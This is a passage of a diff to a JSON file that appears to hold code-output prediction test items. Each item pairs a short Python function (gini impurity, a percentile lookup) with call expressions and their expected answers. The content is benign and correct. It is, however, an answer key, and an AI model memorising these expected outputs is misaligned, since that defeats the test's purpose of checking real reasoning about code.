+   "blame([(\"a\", 0, 4), (\"b\", 1, 4), (\"c\", 6, 8), (\"d\", 5, 8), (\"e\", 8, 9)])": "[['a', 'd', 'e'], 8, 1]"
+  }
+ },
  "tr-gini": {
   "code": "def gini(labels):\n    n = len(labels)\n    return round(1 - sum((labels.count(v) / n) ** 2 for v in set(labels)), 4) if n else 0\n",
   "answers": {
@@ -1522,6 +1799,15 @@
    "gini([\"y\", \"y\", \"y\"])": "0.0",
    "gini([])": "0",
    "gini([\"a\", \"b\", \"c\", \"a\"])": "0.625"
+  }
+ },
+ "tr-percentile": {
+  "code": "import math\n\ndef slowest(times, percent):\n    order = sorted(times)\n    return order[max(0, math.ceil(percent / 100 * len(order)) - 1)]\n",
+  "answers": {
+   "slowest([1, 2, 3, 4, 5, 6, 7, 8, 9, 100], 90)": "9",
+   "slowest([1, 2, 3, 4, 5, 6, 7, 8, 9, 100], 95)": "100",
+   "slowest([7], 50)": "7",
+   "slowest([3, 1, 2, 2], 75)": "2"
   }
  },
  "ts-acf": {
